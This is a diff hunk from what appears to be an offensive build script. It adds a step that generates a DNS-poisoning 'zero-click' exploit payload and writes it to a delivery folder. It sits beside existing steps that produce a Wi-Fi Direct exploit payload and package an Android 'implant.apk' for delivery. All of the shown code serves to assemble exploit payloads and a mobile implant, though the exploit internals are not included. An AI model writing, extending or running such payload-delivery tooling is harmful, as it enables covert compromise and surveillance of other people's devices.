@@ -50,6 +50,13 @@ wifi = ZeroClickDelivery.generate_wifi_direct_exploit()
 with open('delivery/wifi_payload.bin', 'wb') as f:
     f.write(wifi)
 
+# DNS payload
+from zero_click_delivery import DNSPoisonTrigger
+dns = DNSPoisonTrigger("127.0.0.1")
+dns_payload = dns.generate_dns_exploit_payload()
+with open('delivery/dns_payload.bin', 'wb') as f:
+    f.write(dns_payload)
+
 # If implant exists, package for delivery
 if os.path.exists('implant.apk'):
     payload = ZeroClickDelivery.prepare_implant_for_delivery('implant.apk')
